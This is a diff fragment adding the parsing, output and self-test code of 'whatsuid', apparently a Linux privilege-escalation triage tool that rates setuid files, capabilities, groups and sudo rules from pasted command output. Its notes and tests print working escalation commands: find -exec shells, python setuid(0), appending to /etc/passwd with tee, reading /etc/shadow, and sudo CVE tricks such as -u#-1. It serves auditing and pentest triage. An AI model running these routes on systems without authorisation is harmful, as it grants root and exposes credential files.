+        if match(k, note):
+            hits.append(row("search", k, "check", "version", "", note))
+    for k, note in TOPICS.items():
+        if match(k, note):
+            hits.append(row("search", k, "info", "topic", "", note))
+    return hits
+
+
+def list_all():
+    rows = []
+    for k, (aliases, gives, ctx) in sorted(BINS.items()):
+        rows.append(row("list", k, "escalate", "binary", ", ".join(sorted(ctx)),
+                        gives + (f"; also {', '.join(aliases)}" if aliases else "")))
+    for k in sorted(VERSIONED):
+        rows.append(row("list", k, "check", "version", "", ""))
+    for k, (v, _) in sorted(CAPS.items()):
+        rows.append(row("list", k, v, "capability", "", ""))
+    for k, (v, _) in sorted(GROUPS.items()):
+        rows.append(row("list", k, v, "group", "", ""))
+    for k in sorted(TOPICS):
+        rows.append(row("list", k, "info", "topic", "", ""))
+    return rows
+
+
+# ---------- triage ----------
+LS_RE = re.compile(r"([-dlcbps])([rwxsStT-]{9})[.+@]?\s+\d+\s+(\S+)\s+(\S+)\s+.*?\s(/.*?)(?: -> .*)?")
+CAPLINE_RE = re.compile(r"(/\S+)\s+(?:=\s+)?((?:cap_|=|all).*)")
+SUDO_RULE_RE = re.compile(r"\s*\(([^)]*)\)\s*((?:[A-Z_]+:\s*)*)(.+)")
+ID_RE = re.compile(r"uid=\d+\(([^)]*)\).*?groups=(\S+)")
+SUDO_VER_RE = re.compile(r"Sudo version (\d+)\.(\d+)\.(\d+)(?:p(\d+))?")
+
+
+def suid_item(path, mode=None, owner=None, group=None):
+    """Rows for one setuid or setgid file."""
+    name = os.path.basename(path)
+    is_suid = mode is None or mode[2] in "sS"
+    is_sgid = mode is not None and mode[5] in "sS"
+    if mode and not (is_suid or is_sgid):
+        return []
+    who = []
+    if mode:
+        if is_suid:
+            who.append(f"setuid {owner}")
+        if is_sgid:
+            who.append(f"setgid {group}")
+    ctx = ", ".join(who) if who else "setuid"
+    extra = ""
+    if mode and is_suid and owner != "root":
+        extra = f"Runs as {owner}, not root: a move to that account."
+    elif mode and is_sgid and not is_suid:
+        extra = f"Runs with group {group} only: whatsuid {group} says what the group gives."
+    if mode and (mode[2] == "S" or (not is_suid and mode[5] == "S")):
+        return [row("suid", path, "low", ctx, "", "Capital S: the bit is set but the file is not executable "
+                                                   "for that class, so it does nothing.")]
+    key = bin_key(name)
+    base, short = plain(name)
+    if key and "suid" in BINS[key][2]:
+        rows = bin_rows("suid", path, key, path, ("suid",), extra)
+        return [(r[0], r[1], r[2], ctx + " " + r[3].split(" ", 1)[1], r[4], r[5]) for r in rows]
+    for n in (base, short):
+        if n in VERSIONED:
+            return [row("suid", path, "check", ctx, "", " ".join(x for x in (extra, VERSIONED[n]) if x))]
+    if base in DEFAULT_SUID or short in DEFAULT_SUID:
+        return [row("suid", path, "default", ctx, "", extra)]
+    if key:  # known binary, but only its sudo route escalates
+        return [row("suid", path, "check", ctx, "", " ".join(x for x in (
+            extra, "Not setuid on a stock install. Its known escalation is through sudo; as setuid, look "
+                   "for file reads and writes it can do.") if x))]
+    return [row("suid", path, "check", ctx, "", " ".join(x for x in (
+        extra, "Not on a stock install. " + TOPICS["custom"]) if x))]
+
+
+def parse_caps(text):
+    """{capability: set of flags} from getcap's text form (cap_a,cap_b=ep or = cap_a+ep cap_b+i)."""
+    caps = {}
+    for clause in text.split():
+        m = re.fullmatch(r"([a-z_0-9,]*)((?:[=+-][eip]*)+)", clause.lower())
+        if not m:
+            continue
+        names = [n for n in m.group(1).split(",") if n] or ["all"]
+        if names == ["all"]:
+            names = list(CAPS)
+        for op, flags in re.findall(r"([=+-])([eip]*)", m.group(2)):
+            for n in names:
+                cur = caps.setdefault(n, set())
+                if op == "=":
+                    cur.clear()
+                    cur.update(flags)
+                elif op == "+":
+                    cur.update(flags)
+                else:
+                    cur.difference_update(flags)
+    return {n: f for n, f in caps.items() if f}
+
+
+def cap_item(path, text):
+    caps = parse_caps(text)
+    if not caps:
+        return []
+    name = os.path.basename(path)
+    base, short = plain(name)
+    default = DEFAULT_CAPS.get(base) or DEFAULT_CAPS.get(short) or set()
+    rows = []
+    allcaps = len(caps) >= len(CAPS) - 2
+    for cap, flags in sorted(caps.items()):
+        ctx = f"{cap}={''.join(sorted(flags, key='eip'.index))}"
+        if "p" not in flags:
+            rows.append(row("cap", path, "low", ctx, "", "Inheritable only, not permitted: it does not grant the "
+                                                         "capability by itself."))
+            continue
+        if allcaps:
+            rows.append(row("cap", path, "escalate", "all capabilities", "", "Every capability: this program "
+                                                                              "is root in all but UID."))
+            break
+        v, note = CAPS.get(cap, ("check", "Not in whatsuid's table: man 7 capabilities."))
+        if cap in default:
+            rows.append(row("cap", path, "default", ctx, "", f"Normal for {base}."))
+            continue
+        if "e" not in flags:
+            note += (" Permitted but not effective: only a program that raises it itself can use it (most "
+                     "interpreters cannot without help).")
+        key = bin_key(name)
+        if cap == "cap_setuid" and key and "cap" in BINS[key][2] and "e" in flags:
+            rows += [(r[0], r[1], r[2], ctx, r[4], r[5]) for r in bin_rows("cap", path, key, path, ("cap",))]
+            continue
+        rows.append(row("cap", path, v, ctx, "", note))
+    return rows
+
+
+def sudo_version(text):
+    m = SUDO_VER_RE.search(text)
+    if not m:
+        return None
+    return tuple(int(x or 0) for x in m.groups())
+
+
+def sudo_cves(v, has_sudoedit, has_notroot, pwfeedback):
+    out = []
+    if (1, 9, 14, 0) <= v <= (1, 9, 17, 0):
+        out.append("CVE-2025-32463: any user is root through sudo --chroot (fixed in 1.9.17p1).")
+    if (1, 8, 2, 0) <= v <= (1, 8, 31, 2) or (1, 9, 0, 0) <= v <= (1, 9, 5, 1):
+        out.append("Baron Samedit CVE-2021-3156: any user is root (sudoedit -s / says 'not a regular file' when "
+                   "vulnerable).")
+    if has_sudoedit and (1, 8, 0, 0) <= v <= (1, 9, 12, 1):
+        out.append("CVE-2023-22809: with a sudoedit rule, EDITOR='vi -- /etc/sudoers' sudoedit ALLOWEDFILE edits "
+                   "any file.")
+    if has_notroot and v < (1, 8, 28, 0):
+        out.append("CVE-2019-14287: an (ALL, !root) rule runs as root with sudo -u#-1 COMMAND.")
+    if pwfeedback and v < (1, 8, 31, 0):
+        out.append("CVE-2019-18634: pwfeedback is on and this sudo overflows on a long password.")
+    return out
+
+
+def sudo_rows(text):
+    rows = []
+    lines = text.splitlines()
+    defaults = []
+    rules = []
+    in_def = False
+    for line in lines:
+        s = line.strip()
+        if re.match(r"Matching Defaults entries", s):
+            in_def = True
+            continue
+        if in_def and s and not s.startswith("(") and not re.match(r"(User|Runas|Sudoers)\b", s):
+            defaults.append(s)
+            continue
+        in_def = False
+        m = SUDO_RULE_RE.fullmatch(line) if line[:1].isspace() or line.startswith("(") else None
+        if m:
+            rules.append(m.groups())
+    defs = " ".join(defaults)
+    env_keep = re.findall(r"env_keep\s*\+?=\s*\"?([^,\"]+)", defs)
+    keep = " ".join(env_keep).split()
+    pwfeedback = bool(re.search(r"(?<!!)\bpwfeedback\b", defs))
+    no_reset = "!env_reset" in defs
+    ver = sudo_version(text)
+    has_sudoedit = any(re.search(r"\bsudoedit\b", r[2]) for r in rules)
+    has_notroot = any(re.search(r"!\s*(root|#0)\b", r[0]) for r in rules)
+    if ver:
+        cves = sudo_cves(ver, has_sudoedit, has_notroot, pwfeedback)
+        vs = "%d.%d.%d" % ver[:3] + (f"p{ver[3]}" if ver[3] else "")
+        if cves:
+            cves.append("Distros backport fixes without changing the version (Debian 13's 1.9.16p2 has the "
+                        "chroot fix): check the package changelog, or try the bug.")
+        rows.append(row("sudo", f"sudo {vs}", "check" if cves else "info", "version", "",
+                        " ".join(cves) if cves else "No version bug whatsuid knows for this version (distros "
+                                                    "backport fixes, so the changelog is the real answer)."))
+    if "LD_PRELOAD" in keep:
+        rows.append(row("sudo", "env_keep LD_PRELOAD", "escalate", "defaults", "", TOPICS["ld_preload"]))
+    if "LD_LIBRARY_PATH" in keep:
+        rows.append(row("sudo", "env_keep LD_LIBRARY_PATH", "escalate", "defaults", "", TOPICS["ld_library_path"]))
+    for var in keep:
+        if var in ("PYTHONPATH", "PERL5LIB", "PERLLIB", "RUBYLIB", "NODE_PATH", "PATH", "BASH_ENV", "ENV"):
+            rows.append(row("sudo", f"env_keep {var}", "escalate", "defaults", "",
+                            f"{var} is kept: an allowed script or program in that language loads code from a "
+                            f"directory you choose."))
+    if no_reset:
+        rows.append(row("sudo", "!env_reset", "escalate", "defaults", "",
+                        "Your whole environment reaches the command: LD_PRELOAD is still removed, but PATH, "
+                        "PYTHONPATH and similar are not. " + TOPICS["path"]))
+    if pwfeedback and not ver:
+        rows.append(row("sudo", "pwfeedback", "check", "defaults", "",
+                        "pwfeedback is on: sudo before 1.8.31 overflows on a long password (CVE-2019-18634). "
+                        "Pipe sudo -V too to check the version."))
+    for runas, tags, cmds in rules:
+        runas = runas.strip()
+        users = runas.split(":")[0].strip()
+        nopass = "NOPASSWD" in tags
+        notroot = bool(re.search(r"!\s*(root|#0)\b", users))
+        pre = []
+        if not nopass:
+            pre.append("Needs your password.")
+        if notroot and ver and ver < (1, 8, 28, 0):
+            target, prefix = "root", "sudo -u#-1 "
+            pre.append("Excludes root, but this sudo is before 1.8.28: -u#-1 runs it as root (CVE-2019-14287).")
+        elif notroot:
+            target, prefix = "any user but root", "sudo -u USER "
+            pre.append("Runs as any user but root: a move to another account. Sudo before 1.8.28 runs it as root "
+                       "with -u#-1 (CVE-2019-14287): pipe sudo -V with it to check.")
+        elif not users or users == "root" or re.search(r"\bALL\b", users):
+            target, prefix = "root", "sudo "
+        else:
+            target = users.split(",")[0].strip()
+            prefix = f"sudo -u {target} "
+            pre.append(f"Runs as {target}, not root: a move to that account.")
+        verdict = "escalate" if target == "root" else "check"
+        if "SETENV" in tags:
+            pre.append("SETENV: you may set variables, LD_PRELOAD included: " + TOPICS["ld_preload"])
+        rule = f"({runas}) {tags}{cmds}".strip()
+        for cmd in re.split(r",\s*(?=[/!]|ALL\b|sudoedit\b)", cmds):
+            cmd = cmd.strip()
+            if not cmd:
+                continue
+            notes = list(pre)
+            if cmd == "ALL":
+                rows.append(row("sudo", rule, verdict, "sudo ALL", prefix + "-i", " ".join(notes)))
+                continue
+            if cmd.startswith("!"):
+                rows.append(row("sudo", rule, "check", "negated", "",
+                                f"Negated command {safe(cmd)}: easy to get around (copy the binary, or reach it "
+                                f"through another allowed command)."))
+                continue
+            parts = cmd.split()
+            prog, args = parts[0], parts[1:]
+            if args == ['""']:
+                args = []
+            if prog == "sudoedit":
+                notes.append("sudoedit: you edit a copy that sudo writes back. Before 1.9.12p2, EDITOR='vi -- "
+                             "/etc/sudoers' sudoedit ALLOWEDFILE edits other files too (CVE-2023-22809). Old sudo "
+                             "follows symlinks in paths you can write.")
+                rows.append(row("sudo", rule, "check", "sudoedit", "sudoedit " + " ".join(args), " ".join(notes)))
+                continue
+            key = bin_key(prog)
+            if key and "sudo" in BINS[key][2]:
+                for r in bin_rows("sudo", rule, key, prog, ("sudo",)):
+                    route = re.sub(r"\bsudo ", prefix, r[4], count=1)
+                    if not args:
+                        rows.append(row("sudo", rule, verdict, r[3], route, " ".join(notes + [r[5]]).strip()))
+                        continue
+                    why = ("* also matches spaces, slashes and ../, so the route may fit after the fixed part."
+                           if any("*" in a for a in args) else
+                           "Pagers and editors shell out from inside whatever they open; other routes need "
+                           "arguments the rule may not allow.")
+                    rows.append(row("sudo", rule, "check", r[3], prefix + cmd, " ".join(
+                        notes + [f"The rule fixes the arguments. Known route: {route}", r[5], why]).strip()))
+                continue
+            base, short = plain(prog)
+            if base in VERSIONED or short in VERSIONED:
+                notes.append(VERSIONED.get(base) or VERSIONED[short])
+            if re.match(r"/(home|tmp|var/tmp|opt|srv|dev/shm)/", prog) or re.search(r"\.(sh|py|pl|rb|php)$", prog):
+                notes.insert(0, "A script or program outside the system paths: can you write it or its "
+                                "directory? If so, replace it.")
+            notes.append(TOPICS["custom"])
+            rows.append(row("sudo", rule, "check", "sudo (custom)", prefix + cmd, " ".join(notes)))
+    return rows
+
+
+def triage(text):
+    rows = []
+    seen = set()
+    rows += sudo_rows(text)
+    for line in text.splitlines():
+        s = line.strip()
+        if not s or s in seen:
+            continue
+        seen.add(s)
+        m = ID_RE.search(s)
+        if m:
+            for gname in re.findall(r"\d+\(([^)]+)\)", m.group(2)):
+                if gname in GROUPS:
+                    v, note = GROUPS[gname]
+                    rows.append(row("group", gname, v, "group", "", note))
+            continue
+        m = LS_RE.fullmatch(s)
+        if m:
+            rows += suid_item(m.group(5), m.group(2), m.group(3), m.group(4))
+            continue
+        m = CAPLINE_RE.fullmatch(s)
+        if m:
+            rows += cap_item(m.group(1), m.group(2))
+            continue
+        if re.fullmatch(r"/[^\s:]\S*", s) and not SUDO_RULE_RE.fullmatch(line):
+            rows += suid_item(s)
+    return rows
+
+
+# ---------- output ----------
+def width():
+    return max(60, min(shutil.get_terminal_size((100, 24)).columns, 120))
+
+
+def wrap(text, indent):
+    return textwrap.fill(text, width=width(), initial_indent=" " * indent,
+                         subsequent_indent=" " * indent, break_on_hyphens=False)
+
+
+def emit(rows, grouped=False):
+    if not rows:
+        return 1
+    if grouped:
+        rows = sorted(rows, key=lambda r: ORDER.index(r[2]))
+    if not TTY:
+        for r in rows:
+            print("\t".join(safe(x, 4000) for x in r))
+        return 0
+    verdict_col = {"escalate": "1;31", "check": "1;33", "info": "36", "default": "2", "low": "2"}
+    last_v = None
+    defaults = []
+    for r in rows:
+        source, item, verdict, ctx, cmd, note = r
+        if grouped and verdict == "default" and not note:
+            defaults.append(item)
+            continue
+        if grouped and verdict != last_v:
+            if last_v is not None:
+                print()
+            print(col(verdict.upper(), verdict_col[verdict]))
+            last_v = verdict
+        tag = "" if grouped else "  " + col(verdict, verdict_col[verdict])
+        print(f"  {col(safe(item), '1')}  {col(safe(ctx), '36')}{tag}")
+        if cmd:
+            print("    " + col(safe(cmd, 4000), "32"))
+        if note:
+            print(wrap(safe(note, 4000), 4))
+    if defaults:
+        if last_v is not None:
+            print()
+        print(col("DEFAULT", "2") + col("  (normal on a stock install)", "2"))
+        print(wrap(", ".join(safe(d) for d in defaults), 2))
+    return 0
+
+
+def main():
+    args = sys.argv[1:]
+    if args == ["--selftest"]:
+        return selftest()
+    if args and args[0] in ("-h", "--help") or not args and sys.stdin.isatty():
+        print(__doc__.strip())
+        return 0
+    if not args or args == ["-"]:
+        data = sys.stdin.buffer.read(STDIN_CAP + 1)
+        if len(data) > STDIN_CAP:
+            die("input over 4 MiB")
+        rows = triage(data.decode("utf-8", "replace"))
+        if not rows:
+            print("whatsuid: nothing to triage (expected find, ls -l, sudo -l, getcap or id output)",
+                  file=sys.stderr)
+            return 1
+        return emit(rows, grouped=True)
+    for a in args:
+        if a.startswith("-"):
+            die(f"unknown option {safe(a)} (try --help)")
+    if args == ["list"]:
+        return emit(list_all())
+    if len(args) == 1 or all(lookup(a) for a in args):
+        rows = [r for a in args for r in lookup(a)]
+        if rows:
+            return emit(rows)
+    hits = search(args)
+    if not hits:
+        print(f"whatsuid: no match for {safe(' '.join(args))}", file=sys.stderr)
+        return 1
+    return emit(hits)
+
+
+def selftest():
+    import subprocess
+    find_out = "/usr/bin/passwd\n/usr/bin/find\n/usr/local/bin/backup\n/usr/bin/pkexec\n/usr/bin/python3.11\n"
+    ls_out = ("-rwsr-xr-x 1 root root 232416 Apr  3  2023 /usr/bin/sudo\n"
+              "-rwxr-sr-x 1 root shadow 72184 Mar 23  2023 /usr/bin/chage\n"
+              "-rwsr-x--- 1 bob bob 16056 Jan  1 10:00 /opt/tool/vim.basic\n"
+              "-rwSr--r-- 1 root root 10 Jan  1 10:00 /opt/x\n")
+    sudo_l = ("Matching Defaults entries for alice on box:\n"
+              "    env_reset, mail_badpass, env_keep+=LD_PRELOAD,\n    secure_path=/usr/sbin\\:/usr/bin\n\n"
+              "User alice may run the following commands on box:\n"
+              "    (root) NOPASSWD: /usr/bin/find, /usr/bin/less /var/log/*\n"
+              "    (ALL : ALL) ALL\n"
+              "    (bob) /usr/bin/vim /home/bob/notes.txt\n"
+              "    (ALL, !root) NOPASSWD: /bin/bash\n"
+              "    (root) SETENV: NOPASSWD: /opt/backup.sh\n"
+              "    (root) sudoedit /etc/motd\n"
+              "Sudo version 1.8.27\n")
+    getcap = ("/usr/bin/ping cap_net_raw=ep\n/usr/bin/python3.12 cap_setuid=ep\n"
+              "/usr/bin/tar = cap_dac_read_search+ep\n/usr/bin/x cap_setuid+i\n/usr/bin/y =ep\n"
+              "/usr/bin/z cap_net_bind_service,cap_net_admin+p\n")
+    idout = "uid=1000(alice) gid=1000(alice) groups=1000(alice),4(adm),27(sudo),999(docker),46(plugdev)\n"
+    cases = [  # (args, stdin, exit, expected stdout: substring, or a function of stdout)
+        (["find"], None, 0, "lookup\tfind\tescalate\tsetuid (shell)\tfind . -exec /bin/sh -p \\; -quit\t"),
+        (["find"], None, 0, "\tsudo (shell)\tsudo find . -exec /bin/sh \\; -quit\t"),
+        (["python3.12"], None, 0, "\tcap_setuid (shell)\tpython3.12 -c 'import os; os.setuid(0)"),
+        (["vim.basic"], None, 0, "\tsetuid (shell)\tvim.basic -c ':py3 import os"),
+        (["gawk"], None, 0, "\tsudo (shell)\tsudo gawk 'BEGIN"),
+        (["gawk"], None, 0, "\tsetuid (file read and write)\tgawk 1 /etc/shadow\t"),
+        (["nmap"], None, 0, "\tsetuid (file read and write)\tprintf"),
+        (["pkexec"], None, 0, "lookup\tpkexec\tcheck\tversion\t\tPwnKit"),
+        (["passwd"], None, 0, "lookup\tpasswd\tdefault\tsetuid\t"),
+        (["cap_dac_override"], None, 0, "lookup\tcap_dac_override\tescalate\tcapability\t"),
+        (["dac_read_search"], None, 0, "lookup\tcap_dac_read_search\tescalate\t"),
+        (["cap_setuid"], None, 0, "lookup\tcap_setuid\tescalate\tcap_setuid (shell)\tperl -e"),
+        (["docker"], None, 0, "lookup\tdocker\tescalate\tgroup\t"),
+        (["docker"], None, 0, "(unchecked)"),
+        (["write"], None, 0, "lookup\twrite\tinfo\ttopic\t\tWriting files as root"),
+        (["list"], None, 0, "list\tcap_sys_ptrace\tescalate\tcapability"),
+        (["pager"], None, 0, "search\tless\t"),
+        (["zzqqxx"], None, 1, ""),
+        (["shell", "zzqqxx"], None, 1, ""),
+        (["vim.athena"], None, 0, "\tsetuid (shell)\tvim.athena -c"),
+        ([], "-rwxr-sr-x 1 root docker 1 Jan  1 10:00 /opt/g\n", 0, "Runs with group docker only"),
+        ([], "-rwxr-xr-x 1 root root 1 Jan  1 10:00 /opt/plain\n", 1, ""),
+        ([], "-rwsr-xr-x 1 root root 1 Jan  1 10:00 /opt/my tool/find\n", 0, "'/opt/my tool/find' . -exec"),
+        ([], "uid=999(docker) gid=999(docker) groups=999(docker)\n", 0, "group\tdocker\tescalate"),
+        ([], "Matching Defaults entries for a on b:\n    pwfeedback\nSudo version 1.8.25\n", 0,
+         "CVE-2019-18634: pwfeedback"),
+        (["-x"], None, 2, ""),
+        (["\x1b[31m"], None, 1, ""),
+        (["--help"], None, 0, "Exit status"),
+        ([], find_out, 0, "suid\t/usr/bin/find\tescalate\tsetuid (shell)\t/usr/bin/find . -exec /bin/sh -p"),
+        ([], find_out, 0, "suid\t/usr/local/bin/backup\tcheck\tsetuid\t\tNot on a stock install. A setuid"),
+        ([], find_out, 0, "suid\t/usr/bin/pkexec\tcheck\tsetuid\t\tPwnKit"),
+        ([], find_out, 0, "suid\t/usr/bin/passwd\tdefault\tsetuid\t\t\n"),
+        ([], find_out, 0, "suid\t/usr/bin/python3.11\tescalate\tsetuid (shell)\t/usr/bin/python3.11 -c"),
+        ([], find_out, 0, lambda out: out.index("\tescalate\t") < out.index("\tcheck\t") < out.index("\tdefault\t")),
+        ([], ls_out, 0, "suid\t/usr/bin/chage\tdefault\tsetgid shadow\t"),
+        ([], ls_out, 0, "suid\t/opt/tool/vim.basic\tescalate\tsetuid bob (shell)\t/opt/tool/vim.basic -c"),
+        ([], ls_out, 0, "Runs as bob, not root"),
+        ([], ls_out, 0, "suid\t/opt/x\tlow\tsetuid root\t\tCapital S"),
+        ([], ls_out, 0, "suid\t/usr/bin/sudo\tcheck\tsetuid root\t\tVersion bugs"),
+        ([], sudo_l, 0, "sudo\tenv_keep LD_PRELOAD\tescalate\tdefaults\t\t"),
+        ([], sudo_l, 0, "sudo\t(root) NOPASSWD: /usr/bin/find, /usr/bin/less /var/log/*\tescalate\tsudo (shell)\t"
+                        "sudo /usr/bin/find . -exec /bin/sh \\; -quit\t"),
+        ([], sudo_l, 0, "\tcheck\tsudo (shell)\tsudo /usr/bin/less /var/log/*\tThe rule fixes the arguments. Known "
+                        "route: sudo /usr/bin/less /etc/hosts Then type"),
+        ([], sudo_l, 0, "\tsudo -u#-1 /bin/bash\tExcludes root, but this sudo is before 1.8.28"),
+        ([], "    (ALL, !root) NOPASSWD: /bin/bash\n", 0, "\tcheck\tsudo (shell)\tsudo -u USER /bin/bash\t"),
+        ([], "    (root) NOPASSWD: /usr/bin/tee\n", 0, "\tescalate\tsudo (file write)\techo 'LINE' | sudo "
+                                                  "/usr/bin/tee -a /etc/passwd\t"),
+        ([], sudo_l, 0, "sudo\t(ALL : ALL) ALL\tescalate\tsudo ALL\tsudo -i\tNeeds your password.\n"),
+        ([], sudo_l, 0, "\tcheck\tsudo (shell)\tsudo -u bob /usr/bin/vim /home/bob/notes.txt\tNeeds your "
+                        "password. Runs as bob"),
+        ([], sudo_l, 0, "sudo\t(root) SETENV: NOPASSWD: /opt/backup.sh\tcheck\tsudo (custom)\tsudo /opt/backup.sh\t"),
+        ([], sudo_l, 0, "\tcheck\tsudoedit\tsudoedit /etc/motd\t"),
+        ([], sudo_l, 0, "sudo\tsudo 1.8.27\tcheck\tversion\t\tBaron Samedit"),
+        ([], sudo_l, 0, "CVE-2023-22809: with a sudoedit rule"),
+        ([], sudo_l, 0, "CVE-2019-14287: an (ALL, !root) rule"),
+        ([], "Sudo version 1.9.15p5\n", 0, "CVE-2025-32463"),
+        ([], "Sudo version 1.9.17p1\n", 0, "sudo\tsudo 1.9.17p1\tinfo\tversion\t\tNo version bug"),
+        ([], "Sudo version 1.9.5p2\n", 0, lambda out: "Samedit" not in out),
+        ([], getcap, 0, "cap\t/usr/bin/ping\tdefault\tcap_net_raw=ep\t"),
+        ([], getcap, 0, "cap\t/usr/bin/python3.12\tescalate\tcap_setuid=ep\t/usr/bin/python3.12 -c 'import os; "
+                        "os.setuid(0)"),
+        ([], getcap, 0, "cap\t/usr/bin/tar\tescalate\tcap_dac_read_search=ep\t"),
+        ([], getcap, 0, "cap\t/usr/bin/x\tlow\tcap_setuid=i\t"),
+        ([], getcap, 0, "cap\t/usr/bin/y\tescalate\tall capabilities\t"),
+        ([], getcap, 0, "cap\t/usr/bin/z\tlow\tcap_net_admin=p\t"),
+        ([], idout, 0, "group\tdocker\tescalate\tgroup\t\t"),
+        ([], idout, 0, "group\tadm\tinfo\tgroup\t"),
+        ([], idout, 0, "group\tplugdev\tlow\t"),
+        ([], idout, 0, lambda out: "\talice\t" not in out),
+        ([], find_out + sudo_l + getcap + idout, 0, lambda out: out.count("\n") > 20),
+        ([], "nothing useful here\n", 1, ""),
+        ([], "Sorry, user alice may not run sudo on box.\n", 1, ""),
+        ([], "/usr/bin/\x1b]0;evil\x07\n", 0, "\tcheck\tsetuid\t"),
+    ]
+    env = dict(os.environ, NO_COLOR="1")
+    fails = 0
+    for args, stdin, code, want in cases:
+        feed = {"stdin": subprocess.DEVNULL} if stdin is None else {"input": stdin.encode()}
+        r = subprocess.run([sys.executable, os.path.abspath(__file__)] + args,
+                           stdout=subprocess.PIPE, stderr=subprocess.PIPE, env=env, **feed)
+        out, err = r.stdout.decode("utf-8", "replace"), r.stderr.decode("utf-8", "replace")
+        ok = r.returncode == code and (want(out) if callable(want) else want in out)
+        ok = ok and "\x1b" not in out + err and "Traceback" not in err
+        if not ok:
+            print(f"FAIL {safe(' '.join(args) or repr((stdin or '')[:40]), 80)}: exit {r.returncode} (want {code})\n"
+                  f"     out {out[:400]!r}\n     err {err[:300]!r}")
+            fails += 1
+    # Data invariants: every command uses {bin}, aliases map to one entry, no em or en dashes.
+    bad = []
+    for k, (aliases, gives, ctx) in BINS.items():
+        for c, (cmd, note) in ctx.items():
+            if "{bin}" not in cmd:
+                bad.append(f"{k} {c} has no {{bin}}")
+            if c == "suid" and kind(k, c) == "shell" and "-p" not in cmd:
+                bad.append(f"{k} setuid shell without -p")
+        for a in aliases:
+            if a in BINS:
+                bad.append(f"alias {a} is also an entry")
+    blob = repr((BINS, VERSIONED, CAPS, GROUPS, TOPICS, __doc__))
+    if "\u2013" in blob or "\u2014" in blob:
+        bad.append("dash in data")
+    for b in bad:
+        print("FAIL data:", b)
+    fails += bool(bad)
+    # Reader already gone (whatsuid list | head): exit 0, no traceback.
+    p = subprocess.Popen([sys.executable, os.path.realpath(__file__), "list"],
+                         stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+    p.stdout.close()
+    err = p.stderr.read()
+    p.stderr.close()
+    if p.wait() != 0 or b"Traceback" in err:
+        print(f"FAIL closed stdout: exit {p.returncode}, err {err[-200:]!r}")
+        fails += 1
+    print(f"{len(cases) + 2} cases, {fails} failures")
+    return 1 if fails else 0
+
+
+if __name__ == "__main__":
+    try:
+        try:
+            sys.exit(main())
+        finally:
+            sys.stdout.flush()  # a closed pipe must surface here, not at interpreter exit
+    except BrokenPipeError:  # whatsuid list | head
+        os.dup2(os.open(os.devnull, os.O_WRONLY), sys.stdout.fileno())
+        sys.exit(0)
+    except KeyboardInterrupt:
+        sys.exit(130)
